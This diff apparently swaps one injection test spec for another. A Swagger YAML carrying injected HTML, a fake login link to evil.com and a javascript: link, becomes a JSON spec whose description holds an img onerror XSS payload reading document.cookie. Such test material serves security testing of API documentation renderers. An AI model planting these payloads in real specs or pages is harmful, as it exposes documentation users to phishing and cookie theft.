@@ -1,11 +1,20 @@
-swagger: '2.0'
-info:
-  version: 1.0.0
-  title: HTML Injection 
-  description: |
-    <div id="hackedContent">
-      <h2 class="glitch-title">Authenticate to the API Documentation by clicking on below link</h2>
-      <a href="//evil.com">Click here to Login</a>
-      <br><br>
-       <a href="javascript:print(1)">Click here to report any issues</a>
-    </div>
+{
+  "swagger": "2.0",
+  "info": {
+    "title": "XSS Test",
+    "version": "1.0"
+  },
+  "paths": {
+    "/xss": {
+      "get": {
+        "summary": "XSS Test",
+        "description": "<img src=x onerror=confirm(document.cookie)>",
+        "responses": {
+          "200": {
+            "description": "Success"
+          }
+        }
+      }
+    }
+  }
+}
